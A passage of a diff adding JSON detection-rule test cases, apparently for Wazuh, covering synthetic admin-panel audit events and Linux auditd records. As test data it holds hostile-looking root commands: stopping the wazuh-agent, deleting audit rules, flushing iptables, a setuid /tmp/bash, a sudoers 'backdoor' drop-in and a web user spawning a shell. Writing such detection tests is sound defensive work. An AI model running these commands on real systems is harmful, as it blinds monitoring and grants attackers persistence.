+    }
+   },
+   {
+    "log": "{\"vce_audit\": {\"ts\": \"2026-12-13T10:00:00.000Z\", \"user\": \"viewer\", \"admin\": false, \"roles\": [\"all_access\"], \"ip\": \"203.0.113.7\", \"method\": \"GET\", \"path\": \"/api/vncybereye/audit\", \"kind\": \"xem\", \"action\": \"Xem nhật ký hoạt động\", \"target\": \"\", \"detail\": \"\", \"status\": 403, \"result\": \"bi_tu_choi\", \"ms\": 12, \"count\": 1}}",
+    "log_format": "json",
+    "location": "/vce-logs/vncybereye/audit-2026-12-13.json",
+    "expect_all": {
+     "not_rule": [
+      "100608"
+     ]
+    }
+   },
+   {
+    "log": "{\"vce_audit\": {\"ts\": \"2026-12-13T10:00:00.000Z\", \"user\": \"viewer\", \"admin\": false, \"roles\": [\"all_access\"], \"ip\": \"203.0.113.7\", \"method\": \"GET\", \"path\": \"/api/vncybereye/audit\", \"kind\": \"xem\", \"action\": \"Xem nhật ký hoạt động\", \"target\": \"\", \"detail\": \"\", \"status\": 403, \"result\": \"bi_tu_choi\", \"ms\": 12, \"count\": 1}}",
+    "log_format": "json",
+    "location": "/vce-logs/vncybereye/audit-2026-12-13.json",
+    "expect_all": {
+     "not_rule": [
+      "100608"
+     ]
+    }
+   },
+   {
+    "log": "{\"vce_audit\": {\"ts\": \"2026-12-13T10:00:00.000Z\", \"user\": \"viewer\", \"admin\": false, \"roles\": [\"all_access\"], \"ip\": \"203.0.113.7\", \"method\": \"GET\", \"path\": \"/api/vncybereye/audit\", \"kind\": \"xem\", \"action\": \"Xem nhật ký hoạt động\", \"target\": \"\", \"detail\": \"\", \"status\": 403, \"result\": \"bi_tu_choi\", \"ms\": 12, \"count\": 1}}",
+    "log_format": "json",
+    "location": "/vce-logs/vncybereye/audit-2026-12-13.json",
+    "expect": {
+     "rule": "100608",
+     "level": 10
+    }
+   }
+  ]
+ },
+ {
+  "name": "vce-audit/sua-quy-tac",
+  "events": [
+   {
+    "log": "{\"vce_audit\": {\"ts\": \"2026-12-13T10:00:00.000Z\", \"user\": \"admin\", \"admin\": true, \"roles\": [\"all_access\"], \"ip\": \"203.0.113.7\", \"method\": \"POST\", \"path\": \"/api/vncybereye/rules/file\", \"kind\": \"bao_mat\", \"action\": \"Sửa tệp quy tắc phát hiện\", \"target\": \"local_rules.xml\", \"detail\": \"sửa nội dung (812 byte)\", \"status\": 200, \"result\": \"thanh_cong\", \"ms\": 12, \"count\": 1}}",
+    "log_format": "json",
+    "location": "/vce-logs/vncybereye/audit-2026-12-13.json",
+    "expect": {
+     "rule": "100606",
+     "level": 9,
+     "group": "config_changed",
+     "desc": "Sửa tệp quy tắc phát hiện local_rules.xml"
+    }
+   }
+  ]
+ },
+ {
+  "name": "vce-audit/doi-phan-quyen",
+  "events": [
+   {
+    "log": "{\"vce_audit\": {\"ts\": \"2026-12-13T10:00:00.000Z\", \"user\": \"admin\", \"admin\": true, \"roles\": [\"all_access\"], \"ip\": \"203.0.113.7\", \"method\": \"PUT\", \"path\": \"/api/v1/configuration/internalusers/ketoan\", \"kind\": \"bao_mat\", \"action\": \"Thay đổi tài khoản / phân quyền\", \"target\": \"internalusers/ketoan\", \"detail\": \"\", \"status\": 200, \"result\": \"thanh_cong\", \"ms\": 12, \"count\": 1}}",
+    "log_format": "json",
+    "location": "/vce-logs/vncybereye/audit-2026-12-13.json",
+    "expect": {
+     "rule": "100609",
+     "level": 12,
+     "group": "account_changed"
+    }
+   }
+  ]
+ },
+ {
+  "name": "vce-audit/xu-ly-canh-bao",
+  "events": [
+   {
+    "log": "{\"vce_audit\": {\"ts\": \"2026-12-13T10:00:00.000Z\", \"user\": \"admin\", \"admin\": true, \"roles\": [\"all_access\"], \"ip\": \"203.0.113.7\", \"method\": \"POST\", \"path\": \"/api/vncybereye/triage\", \"kind\": \"thay_doi\", \"action\": \"Cập nhật xử lý cảnh báo\", \"target\": \"3 cảnh báo\", \"detail\": \"status=dong conclusion=nham\", \"status\": 200, \"result\": \"thanh_cong\", \"ms\": 12, \"count\": 1}}",
+    "log_format": "json",
+    "location": "/vce-logs/vncybereye/audit-2026-12-13.json",
+    "expect": {
+     "rule": "100605",
+     "level": 5
+    }
+   }
+  ]
+ },
+ {
+  "name": "vce-audit/loi",
+  "events": [
+   {
+    "log": "{\"vce_audit\": {\"ts\": \"2026-12-13T10:00:00.000Z\", \"user\": \"admin\", \"admin\": true, \"roles\": [\"all_access\"], \"ip\": \"203.0.113.7\", \"method\": \"POST\", \"path\": \"/api/vncybereye/group\", \"kind\": \"bao_mat\", \"action\": \"Thay đổi nhóm máy / cấu hình giám sát\", \"target\": \"\", \"detail\": \"\", \"status\": 502, \"result\": \"loi\", \"ms\": 12, \"count\": 1}}",
+    "log_format": "json",
+    "location": "/vce-logs/vncybereye/audit-2026-12-13.json",
+    "expect": {
+     "rule": "100610",
+     "level": 4
+    }
+   }
+  ]
+ },
+ {
+  "name": "pack-linux/root-command-logged-100700",
+  "events": [
+   {
+    "log": "type=SYSCALL msg=audit(1765700000.001:5001): arch=c000003e syscall=59 success=yes exit=0 a0=55d5c2 a1=55d5c3 a2=55d5c4 a3=0 items=2 ppid=2201 pid=5001 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=3 comm=\"apt\" exe=\"/usr/bin/apt\" subj=unconfined key=\"vce_rootcmd\" type=EXECVE msg=audit(1765700000.001:5001): argc=2 a0=\"apt\" a1=\"update\" type=CWD msg=audit(1765700000.001:5001): cwd=\"/root\" type=PATH msg=audit(1765700000.001:5001): item=0 name=\"/usr/bin/apt\" inode=1234 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL cap_fp=0 cap_fi=0 cap_fe=0 cap_fver=0 type=PROCTITLE msg=audit(1765700000.001:5001): proctitle=6E6F6E65",
+    "log_format": "audit",
+    "location": "/var/log/audit/audit.log",
+    "expect": {
+     "rule": "100700",
+     "level": 3,
+     "group": "linux_server_pack"
+    }
+   }
+  ]
+ },
+ {
+  "name": "pack-linux/recon-tool-as-root-100701",
+  "events": [
+   {
+    "log": "type=SYSCALL msg=audit(1765700000.002:5002): arch=c000003e syscall=59 success=yes exit=0 a0=55d5c2 a1=55d5c3 a2=55d5c4 a3=0 items=2 ppid=2201 pid=5002 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=3 comm=\"nmap\" exe=\"/usr/bin/nmap\" subj=unconfined key=\"vce_rootcmd\" type=EXECVE msg=audit(1765700000.002:5002): argc=3 a0=\"nmap\" a1=\"-sS\" a2=\"10.0.0.0/24\" type=CWD msg=audit(1765700000.002:5002): cwd=\"/root\" type=PATH msg=audit(1765700000.002:5002): item=0 name=\"/usr/bin/nmap\" inode=1234 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL cap_fp=0 cap_fi=0 cap_fe=0 cap_fver=0 type=PROCTITLE msg=audit(1765700000.002:5002): proctitle=6E6F6E65",
+    "log_format": "audit",
+    "location": "/var/log/audit/audit.log",
+    "expect": {
+     "rule": "100701",
+     "level": 10
+    }
+   }
+  ]
+ },
+ {
+  "name": "pack-linux/stop-wazuh-agent-100702",
+  "events": [
+   {
+    "log": "type=SYSCALL msg=audit(1765700000.003:5003): arch=c000003e syscall=59 success=yes exit=0 a0=55d5c2 a1=55d5c3 a2=55d5c4 a3=0 items=2 ppid=2201 pid=5003 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=3 comm=\"systemctl\" exe=\"/usr/bin/systemctl\" subj=unconfined key=\"vce_rootcmd\" type=EXECVE msg=audit(1765700000.003:5003): argc=3 a0=\"systemctl\" a1=\"stop\" a2=\"wazuh-agent\" type=CWD msg=audit(1765700000.003:5003): cwd=\"/root\" type=PATH msg=audit(1765700000.003:5003): item=0 name=\"/usr/bin/systemctl\" inode=1234 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL cap_fp=0 cap_fi=0 cap_fe=0 cap_fver=0 type=PROCTITLE msg=audit(1765700000.003:5003): proctitle=6E6F6E65",
+    "log_format": "audit",
+    "location": "/var/log/audit/audit.log",
+    "expect": {
+     "rule": "100702",
+     "level": 12,
+     "desc": "systemctl stop wazuh-agent"
+    }
+   }
+  ]
+ },
+ {
+  "name": "pack-linux/stop-auditd-service-form-100702",
+  "events": [
+   {
+    "log": "type=SYSCALL msg=audit(1765700000.004:5004): arch=c000003e syscall=59 success=yes exit=0 a0=55d5c2 a1=55d5c3 a2=55d5c4 a3=0 items=2 ppid=2201 pid=5004 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=3 comm=\"service\" exe=\"/usr/sbin/service\" subj=unconfined key=\"vce_rootcmd\" type=EXECVE msg=audit(1765700000.004:5004): argc=3 a0=\"service\" a1=\"auditd\" a2=\"stop\" type=CWD msg=audit(1765700000.004:5004): cwd=\"/root\" type=PATH msg=audit(1765700000.004:5004): item=0 name=\"/usr/sbin/service\" inode=1234 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL cap_fp=0 cap_fi=0 cap_fe=0 cap_fver=0 type=PROCTITLE msg=audit(1765700000.004:5004): proctitle=6E6F6E65",
+    "log_format": "audit",
+    "location": "/var/log/audit/audit.log",
+    "expect": {
+     "rule": "100702",
+     "level": 12
+    }
+   }
+  ]
+ },
+ {
+  "name": "pack-linux/delete-audit-rules-100702",
+  "events": [
+   {
+    "log": "type=SYSCALL msg=audit(1765700000.005:5005): arch=c000003e syscall=59 success=yes exit=0 a0=55d5c2 a1=55d5c3 a2=55d5c4 a3=0 items=2 ppid=2201 pid=5005 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=3 comm=\"auditctl\" exe=\"/usr/sbin/auditctl\" subj=unconfined key=\"vce_rootcmd\" type=EXECVE msg=audit(1765700000.005:5005): argc=2 a0=\"auditctl\" a1=\"-D\" type=CWD msg=audit(1765700000.005:5005): cwd=\"/root\" type=PATH msg=audit(1765700000.005:5005): item=0 name=\"/usr/sbin/auditctl\" inode=1234 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL cap_fp=0 cap_fi=0 cap_fe=0 cap_fver=0 type=PROCTITLE msg=audit(1765700000.005:5005): proctitle=6E6F6E65",
+    "log_format": "audit",
+    "location": "/var/log/audit/audit.log",
+    "expect": {
+     "rule": "100702"
+    }
+   }
+  ]
+ },
+ {
+  "name": "pack-linux/flush-firewall-100702",
+  "events": [
+   {
+    "log": "type=SYSCALL msg=audit(1765700000.006:5006): arch=c000003e syscall=59 success=yes exit=0 a0=55d5c2 a1=55d5c3 a2=55d5c4 a3=0 items=2 ppid=2201 pid=5006 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=3 comm=\"iptables\" exe=\"/usr/sbin/iptables\" subj=unconfined key=\"vce_rootcmd\" type=EXECVE msg=audit(1765700000.006:5006): argc=2 a0=\"iptables\" a1=\"-F\" type=CWD msg=audit(1765700000.006:5006): cwd=\"/root\" type=PATH msg=audit(1765700000.006:5006): item=0 name=\"/usr/sbin/iptables\" inode=1234 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL cap_fp=0 cap_fi=0 cap_fe=0 cap_fver=0 type=PROCTITLE msg=audit(1765700000.006:5006): proctitle=6E6F6E65",
+    "log_format": "audit",
+    "location": "/var/log/audit/audit.log",
+    "expect": {
+     "rule": "100702"
+    }
+   }
+  ]
+ },
+ {
+  "name": "pack-linux/restart-nginx-is-not-evasion",
+  "events": [
+   {
+    "log": "type=SYSCALL msg=audit(1765700000.007:5007): arch=c000003e syscall=59 success=yes exit=0 a0=55d5c2 a1=55d5c3 a2=55d5c4 a3=0 items=2 ppid=2201 pid=5007 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=3 comm=\"systemctl\" exe=\"/usr/bin/systemctl\" subj=unconfined key=\"vce_rootcmd\" type=EXECVE msg=audit(1765700000.007:5007): argc=3 a0=\"systemctl\" a1=\"restart\" a2=\"nginx\" type=CWD msg=audit(1765700000.007:5007): cwd=\"/root\" type=PATH msg=audit(1765700000.007:5007): item=0 name=\"/usr/bin/systemctl\" inode=1234 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL cap_fp=0 cap_fi=0 cap_fe=0 cap_fver=0 type=PROCTITLE msg=audit(1765700000.007:5007): proctitle=6E6F6E65",
+    "log_format": "audit",
+    "location": "/var/log/audit/audit.log",
+    "expect": {
+     "rule": "100700",
+     "level": 3,
+     "not_rule": [
+      "100702"
+     ]
+    }
+   }
+  ]
+ },
+ {
+  "name": "pack-linux/stop-unrelated-service-is-not-evasion",
+  "events": [
+   {
+    "log": "type=SYSCALL msg=audit(1765700000.008:5008): arch=c000003e syscall=59 success=yes exit=0 a0=55d5c2 a1=55d5c3 a2=55d5c4 a3=0 items=2 ppid=2201 pid=5008 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=3 comm=\"systemctl\" exe=\"/usr/bin/systemctl\" subj=unconfined key=\"vce_rootcmd\" type=EXECVE msg=audit(1765700000.008:5008): argc=3 a0=\"systemctl\" a1=\"stop\" a2=\"auditd-helper\" type=CWD msg=audit(1765700000.008:5008): cwd=\"/root\" type=PATH msg=audit(1765700000.008:5008): item=0 name=\"/usr/bin/systemctl\" inode=1234 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL cap_fp=0 cap_fi=0 cap_fe=0 cap_fver=0 type=PROCTITLE msg=audit(1765700000.008:5008): proctitle=6E6F6E65",
+    "log_format": "audit",
+    "location": "/var/log/audit/audit.log",
+    "expect": {
+     "rule": "100700",
+     "not_rule": [
+      "100702"
+     ]
+    }
+   }
+  ]
+ },
+ {
+  "name": "pack-linux/chmod-setuid-100703",
+  "events": [
+   {
+    "log": "type=SYSCALL msg=audit(1765700000.009:5009): arch=c000003e syscall=59 success=yes exit=0 a0=55d5c2 a1=55d5c3 a2=55d5c4 a3=0 items=2 ppid=2201 pid=5009 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=3 comm=\"chmod\" exe=\"/usr/bin/chmod\" subj=unconfined key=\"vce_rootcmd\" type=EXECVE msg=audit(1765700000.009:5009): argc=3 a0=\"chmod\" a1=\"u+s\" a2=\"/tmp/bash\" type=CWD msg=audit(1765700000.009:5009): cwd=\"/root\" type=PATH msg=audit(1765700000.009:5009): item=0 name=\"/usr/bin/chmod\" inode=1234 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL cap_fp=0 cap_fi=0 cap_fe=0 cap_fver=0 type=PROCTITLE msg=audit(1765700000.009:5009): proctitle=6E6F6E65",
+    "log_format": "audit",
+    "location": "/var/log/audit/audit.log",
+    "expect": {
+     "rule": "100703",
+     "level": 10,
+     "desc": "/tmp/bash"
+    }
+   }
+  ]
+ },
+ {
+  "name": "pack-linux/chmod-4755-100703",
+  "events": [
+   {
+    "log": "type=SYSCALL msg=audit(1765700000.010:5010): arch=c000003e syscall=59 success=yes exit=0 a0=55d5c2 a1=55d5c3 a2=55d5c4 a3=0 items=2 ppid=2201 pid=5010 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=3 comm=\"chmod\" exe=\"/usr/bin/chmod\" subj=unconfined key=\"vce_rootcmd\" type=EXECVE msg=audit(1765700000.010:5010): argc=3 a0=\"chmod\" a1=\"4755\" a2=\"/tmp/x\" type=CWD msg=audit(1765700000.010:5010): cwd=\"/root\" type=PATH msg=audit(1765700000.010:5010): item=0 name=\"/usr/bin/chmod\" inode=1234 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL cap_fp=0 cap_fi=0 cap_fe=0 cap_fver=0 type=PROCTITLE msg=audit(1765700000.010:5010): proctitle=6E6F6E65",
+    "log_format": "audit",
+    "location": "/var/log/audit/audit.log",
+    "expect": {
+     "rule": "100703"
+    }
+   }
+  ]
+ },
+ {
+  "name": "pack-linux/chmod-755-not-setuid",
+  "events": [
+   {
+    "log": "type=SYSCALL msg=audit(1765700000.011:5011): arch=c000003e syscall=59 success=yes exit=0 a0=55d5c2 a1=55d5c3 a2=55d5c4 a3=0 items=2 ppid=2201 pid=5011 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=3 comm=\"chmod\" exe=\"/usr/bin/chmod\" subj=unconfined key=\"vce_rootcmd\" type=EXECVE msg=audit(1765700000.011:5011): argc=3 a0=\"chmod\" a1=\"755\" a2=\"/opt/app/run.sh\" type=CWD msg=audit(1765700000.011:5011): cwd=\"/root\" type=PATH msg=audit(1765700000.011:5011): item=0 name=\"/usr/bin/chmod\" inode=1234 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL cap_fp=0 cap_fi=0 cap_fe=0 cap_fver=0 type=PROCTITLE msg=audit(1765700000.011:5011): proctitle=6E6F6E65",
+    "log_format": "audit",
+    "location": "/var/log/audit/audit.log",
+    "expect": {
+     "rule": "100700",
+     "not_rule": [
+      "100703"
+     ]
+    }
+   }
+  ]
+ },
+ {
+  "name": "pack-linux/identity-file-written-100710",
+  "events": [
+   {
+    "log": "type=SYSCALL msg=audit(1765700000.012:5012): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=5600 a2=241 a3=1b6 items=2 ppid=2201 pid=5012 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=3 comm=\"useradd\" exe=\"/usr/sbin/useradd\" subj=unconfined key=\"vce_identity\" type=CWD msg=audit(1765700000.012:5012): cwd=\"/root\" type=PATH msg=audit(1765700000.012:5012): item=0 name=\"/etc/\" inode=26 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT cap_fp=0 cap_fi=0 cap_fe=0 cap_fver=0 type=PATH msg=audit(1765700000.012:5012): item=1 name=\"/etc/passwd\" inode=99 dev=08:01 mode=0100640 ouid=0 ogid=0 rdev=00:00 nametype=CREATE cap_fp=0 cap_fi=0 cap_fe=0 cap_fver=0 type=PROCTITLE msg=audit(1765700000.012:5012): proctitle=6E6F6E65",
+    "log_format": "audit",
+    "location": "/var/log/audit/audit.log",
+    "expect": {
+     "rule": "100710",
+     "level": 8,
+     "desc": "/etc/passwd"
+    }
+   }
+  ]
+ },
+ {
+  "name": "pack-linux/sudoers-dropin-created-100711",
+  "events": [
+   {
+    "log": "type=SYSCALL msg=audit(1765700000.013:5013): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=5600 a2=241 a3=1b6 items=2 ppid=2201 pid=5013 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=3 comm=\"vim.basic\" exe=\"/usr/bin/vim.basic\" subj=unconfined key=\"vce_priv\" type=CWD msg=audit(1765700000.013:5013): cwd=\"/root\" type=PATH msg=audit(1765700000.013:5013): item=0 name=\"/etc/sudoers.d/\" inode=26 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT cap_fp=0 cap_fi=0 cap_fe=0 cap_fver=0 type=PATH msg=audit(1765700000.013:5013): item=1 name=\"/etc/sudoers.d/backdoor\" inode=99 dev=08:01 mode=0100640 ouid=0 ogid=0 rdev=00:00 nametype=CREATE cap_fp=0 cap_fi=0 cap_fe=0 cap_fver=0 type=PROCTITLE msg=audit(1765700000.013:5013): proctitle=6E6F6E65",
+    "log_format": "audit",
+    "location": "/var/log/audit/audit.log",
+    "expect": {
+     "rule": "100711",
+     "level": 12,
+     "desc": "/etc/sudoers.d/backdoor"
+    }
+   }
+  ]
+ },
+ {
+  "name": "pack-linux/sshd-config-edited-100712",
+  "events": [
+   {
+    "log": "type=SYSCALL msg=audit(1765700000.014:5014): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=5600 a2=241 a3=1b6 items=2 ppid=2201 pid=5014 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=3 comm=\"nano\" exe=\"/usr/bin/nano\" subj=unconfined key=\"vce_sshd\" type=CWD msg=audit(1765700000.014:5014): cwd=\"/root\" type=PATH msg=audit(1765700000.014:5014): item=0 name=\"/etc/ssh/\" inode=26 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT cap_fp=0 cap_fi=0 cap_fe=0 cap_fver=0 type=PATH msg=audit(1765700000.014:5014): item=1 name=\"/etc/ssh/sshd_config\" inode=99 dev=08:01 mode=0100640 ouid=0 ogid=0 rdev=00:00 nametype=CREATE cap_fp=0 cap_fi=0 cap_fe=0 cap_fver=0 type=PROCTITLE msg=audit(1765700000.014:5014): proctitle=6E6F6E65",
+    "log_format": "audit",
+    "location": "/var/log/audit/audit.log",
+    "expect": {
+     "rule": "100712",
+     "level": 8
+    }
+   }
+  ]
+ },
+ {
+  "name": "pack-linux/cron-file-by-user-100713",
+  "events": [
+   {
+    "log": "type=SYSCALL msg=audit(1765700000.015:5015): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=5600 a2=241 a3=1b6 items=2 ppid=2201 pid=5015 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=3 comm=\"tee\" exe=\"/usr/bin/tee\" subj=unconfined key=\"vce_persist\" type=CWD msg=audit(1765700000.015:5015): cwd=\"/root\" type=PATH msg=audit(1765700000.015:5015): item=0 name=\"/etc/cron.d/\" inode=26 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT cap_fp=0 cap_fi=0 cap_fe=0 cap_fver=0 type=PATH msg=audit(1765700000.015:5015): item=1 name=\"/etc/cron.d/update\" inode=99 dev=08:01 mode=0100640 ouid=0 ogid=0 rdev=00:00 nametype=CREATE cap_fp=0 cap_fi=0 cap_fe=0 cap_fver=0 type=PROCTITLE msg=audit(1765700000.015:5015): proctitle=6E6F6E65",
+    "log_format": "audit",
+    "location": "/var/log/audit/audit.log",
+    "expect": {
+     "rule": "100713",
+     "level": 10,
+     "desc": "/etc/cron.d/update"
+    }
+   }
+  ]
+ },
+ {
+  "name": "pack-linux/cron-file-by-dpkg-is-low-100714",
+  "events": [
+   {
+    "log": "type=SYSCALL msg=audit(1765700000.016:5016): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=5600 a2=241 a3=1b6 items=2 ppid=2201 pid=5016 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=3 comm=\"dpkg\" exe=\"/usr/bin/dpkg\" subj=unconfined key=\"vce_persist\" type=CWD msg=audit(1765700000.016:5016): cwd=\"/root\" type=PATH msg=audit(1765700000.016:5016): item=0 name=\"/etc/cron.d/\" inode=26 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT cap_fp=0 cap_fi=0 cap_fe=0 cap_fver=0 type=PATH msg=audit(1765700000.016:5016): item=1 name=\"/etc/cron.d/sysstat\" inode=99 dev=08:01 mode=0100640 ouid=0 ogid=0 rdev=00:00 nametype=CREATE cap_fp=0 cap_fi=0 cap_fe=0 cap_fver=0 type=PROCTITLE msg=audit(1765700000.016:5016): proctitle=6E6F6E65",
+    "log_format": "audit",
+    "location": "/var/log/audit/audit.log",
+    "expect": {
+     "rule": "100714",
+     "level": 4
+    }
+   }
+  ]
+ },
+ {
+  "name": "pack-linux/kernel-module-by-user-100715",
+  "events": [
+   {
+    "log": "type=SYSCALL msg=audit(1765700000.017:5017): arch=c000003e syscall=313 success=yes exit=0 a0=3 a1=5600 a2=0 a3=0 items=0 ppid=2201 pid=5017 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=3 comm=\"insmod\" exe=\"/usr/bin/kmod\" subj=unconfined key=\"vce_kmod\" type=PROCTITLE msg=audit(1765700000.017:5017): proctitle=6E6F6E65",
+    "log_format": "audit",
+    "location": "/var/log/audit/audit.log",
+    "expect": {
+     "rule": "100715",
+     "level": 12
+    }
+   }
+  ]
+ },
+ {
+  "name": "pack-linux/kernel-module-at-boot-100716",
+  "events": [
+   {
+    "log": "type=SYSCALL msg=audit(1765700000.018:5018): arch=c000003e syscall=313 success=yes exit=0 a0=3 a1=5600 a2=0 a3=0 items=0 ppid=2201 pid=5018 auid=4294967295 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=3 comm=\"insmod\" exe=\"/usr/bin/kmod\" subj=unconfined key=\"vce_kmod\" type=PROCTITLE msg=audit(1765700000.018:5018): proctitle=6E6F6E65",
+    "log_format": "audit",
+    "location": "/var/log/audit/audit.log",
+    "expect": {
+     "rule": "100716",
+     "level": 3,
+     "not_rule": [
+      "100715"
+     ]
+    }
+   }
+  ]
+ },
+ {
+  "name": "pack-web/web-user-runs-sendmail-100720",
+  "events": [
+   {
+    "log": "type=SYSCALL msg=audit(1765700000.019:5019): arch=c000003e syscall=59 success=yes exit=0 a0=55d5c2 a1=55d5c3 a2=55d5c4 a3=0 items=2 ppid=2201 pid=5019 auid=4294967295 uid=33 gid=33 euid=33 suid=33 fsuid=33 egid=33 sgid=33 fsgid=33 tty=(none) ses=4294967295 comm=\"sendmail\" exe=\"/usr/sbin/sendmail\" subj=unconfined key=\"vce_webexec\" type=EXECVE msg=audit(1765700000.019:5019): argc=3 a0=\"/usr/sbin/sendmail\" a1=\"-t\" a2=\"-i\" type=CWD msg=audit(1765700000.019:5019): cwd=\"/var/www/html\" type=PATH msg=audit(1765700000.019:5019): item=0 name=\"/usr/sbin/sendmail\" inode=1234 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL cap_fp=0 cap_fi=0 cap_fe=0 cap_fver=0 type=PROCTITLE msg=audit(1765700000.019:5019): proctitle=6E6F6E65",
+    "log_format": "audit",
+    "location": "/var/log/audit/audit.log",
+    "expect": {
+     "rule": "100720",
+     "level": 5
+    }
+   }
+  ]
+ },
+ {
+  "name": "pack-web/web-user-opens-shell-100721",
+  "events": [
+   {
+    "log": "type=SYSCALL msg=audit(1765700000.020:5020): arch=c000003e syscall=59 success=yes exit=0 a0=55d5c2 a1=55d5c3 a2=55d5c4 a3=0 items=2 ppid=2201 pid=5020 auid=4294967295 uid=33 gid=33 euid=33 suid=33 fsuid=33 egid=33 sgid=33 fsgid=33 tty=(none) ses=4294967295 comm=\"dash\" exe=\"/usr/bin/dash\" subj=unconfined key=\"vce_webexec\" type=EXECVE msg=audit(1765700000.020:5020): argc=3 a0=\"sh\" a1=\"-c\" a2=\"id\" type=CWD msg=audit(1765700000.020:5020): cwd=\"/var/www/html/uploads\" type=PATH msg=audit(1765700000.020:5020): item=0 name=\"/usr/bin/dash\" inode=1234 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL cap_fp=0 cap_fi=0 cap_fe=0 cap_fver=0 type=PROCTITLE msg=audit(1765700000.020:5020): proctitle=6E6F6E65",
+    "log_format": "audit",
+    "location": "/var/log/audit/audit.log",
+    "expect": {
+     "rule": "100721",
+     "level": 8
+    }
+   }
+  ]
+ },
+ {
+  "name": "pack-web/web-user-runs-id-100722",
+  "events": [
+   {
+    "log": "type=SYSCALL msg=audit(1765700000.021:5021): arch=c000003e syscall=59 success=yes exit=0 a0=55d5c2 a1=55d5c3 a2=55d5c4 a3=0 items=2 ppid=2201 pid=5021 auid=4294967295 uid=33 gid=33 euid=33 suid=33 fsuid=33 egid=33 sgid=33 fsgid=33 tty=(none) ses=4294967295 comm=\"id\" exe=\"/usr/bin/id\" subj=unconfined key=\"vce_webexec\" type=EXECVE msg=audit(1765700000.021:5021): argc=1 a0=\"id\" type=CWD msg=audit(1765700000.021:5021): cwd=\"/var/www/html/uploads\" type=PATH msg=audit(1765700000.021:5021): item=0 name=\"/usr/bin/id\" inode=1234 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL cap_fp=0 cap_fi=0 cap_fe=0 cap_fver=0 type=PROCTITLE msg=audit(1765700000.021:5021): proctitle=6E6F6E65",
+    "log_format": "audit",
+    "location": "/var/log/audit/audit.log",
+    "expect": {
+     "rule": "100722",
+     "level": 12,
+     "group": "attack"
+    }
+   }
+  ]
+ },
+ {
+  "name": "pack-web/web-user-runs-curl-100722",
+  "events": [
+   {
